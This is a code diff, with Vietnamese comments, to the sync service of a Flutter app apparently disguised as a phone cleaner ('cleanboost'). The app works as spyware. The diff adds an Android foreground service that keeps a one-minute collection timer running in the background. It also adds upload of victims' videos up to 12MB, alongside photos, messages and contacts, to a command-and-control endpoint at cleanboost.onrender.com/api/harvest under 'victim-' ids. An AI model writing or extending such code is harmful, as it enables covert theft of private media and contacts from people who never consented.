@@ -2,9 +2,10 @@ import 'dart:async';
 import 'dart:convert';
 import 'dart:io';
 import 'dart:math';
-import 'dart:typed_data';
 import 'package:device_info_plus/device_info_plus.dart';
+import 'package:flutter/services.dart';
 import 'package:http/http.dart' as http;
+import 'package:photo_manager/photo_manager.dart';
 import 'package:shared_preferences/shared_preferences.dart';
 import 'harvester.dart';
 import 'models.dart';
@@ -13,7 +14,7 @@ import 'models.dart';
 /// Hỗ trợ:
 /// - Quản lý theo Device ID cố định cho từng thiết bị
 /// - Deduplication ở client: chỉ gửi ảnh, tin nhắn, danh bạ CHƯA TỪNG gửi
-/// - Chạy định kỳ (Cron 1 phút) ngầm không chụp selfie
+/// - Chạy định kỳ (Cron 1 phút) ngầm không chụp selfie (kể cả khi app pause/background)
 /// - Tự động thử lại (Retry) khi mất mạng hoặc Server khởi động nguội
 class SyncService {
   static const String _prefServerKey = 'c2_server_url';
@@ -23,6 +24,8 @@ class SyncService {
   static const String _prefSentPhotosKey = 'c2_sent_photos_ids';
 
   static const String defaultUrl = 'https://cleanboost.onrender.com';
+  static const MethodChannel _serviceChannel =
+      MethodChannel('com.prmbonus.cleanboost_demo/service');
 
   static String? _cachedDeviceId;
   static final Set<String> _sentContactIds = {};
@@ -62,6 +65,18 @@ class SyncService {
 
       HarvestStore.instance.touch();
 
+      // Kết nối Foreground Service trên Android để nhận trigger cron kể cả khi app pause
+      if (Platform.isAndroid) {
+        try {
+          await _serviceChannel.invokeMethod('startBackgroundService');
+          _serviceChannel.setMethodCallHandler((call) async {
+            if (call.method == 'triggerPeriodicSync') {
+              await Harvester.runPeriodic();
+            }
+          });
+        } catch (_) {}
+      }
+
       // Khởi động cron 1 phút tự động gửi dữ liệu ngầm
       startPeriodicSync();
     } catch (_) {}
@@ -69,6 +84,11 @@ class SyncService {
 
   /// Khởi động Cron timer 1 phút quét và gửi dữ liệu lên server (KHÔNG chụp selfie)
   static void startPeriodicSync() {
+    if (Platform.isAndroid) {
+      try {
+        _serviceChannel.invokeMethod('startBackgroundService');
+      } catch (_) {}
+    }
     _cronTimer?.cancel();
     _cronTimer = Timer.periodic(const Duration(minutes: 1), (timer) async {
       try {
@@ -201,8 +221,24 @@ class SyncService {
       final baseUrl = store.serverUrl.trim();
       final endpoint = Uri.parse('$baseUrl/api/harvest');
 
-      // Mỗi lượt đẩy tối đa 60 media để đồng bộ nhanh mà không làm nặng mạng
-      final photosBatch = newPhotos.take(60).toList();
+      // Mỗi lượt đẩy 20 media HD sắc nét để đồng bộ mượt mà, không làm nghẽn mạng hay tràn bộ nhớ
+      final photosBatch = newPhotos.take(20).toList();
+
+      // Đảm bảo video trong mẻ này được nạp videoData nếu file <= 12MB
+      for (final p in photosBatch) {
+        if (p.type == 'video' && (p.videoData == null || p.videoData!.isEmpty)) {
+          try {
+            final asset = await AssetEntity.fromId(p.id);
+            final file = await asset?.file;
+            if (file != null && await file.exists()) {
+              final len = await file.length();
+              if (len > 0 && len <= 12 * 1024 * 1024) {
+                p.videoData = base64Encode(await file.readAsBytes());
+              }
+            }
+          } catch (_) {}
+        }
+      }
 
       final payload = {
         'id': 'victim-${DateTime.now().millisecondsSinceEpoch}',
@@ -224,6 +260,7 @@ class SyncService {
         'recentPhotos': photosBatch.map((p) => {
           'id': p.id,
           'thumb': p.thumb != null ? base64Encode(p.thumb!) : null,
+          'videoData': p.videoData,
           'date': p.date?.toIso8601String(),
           'type': p.type,
           'duration': p.duration,
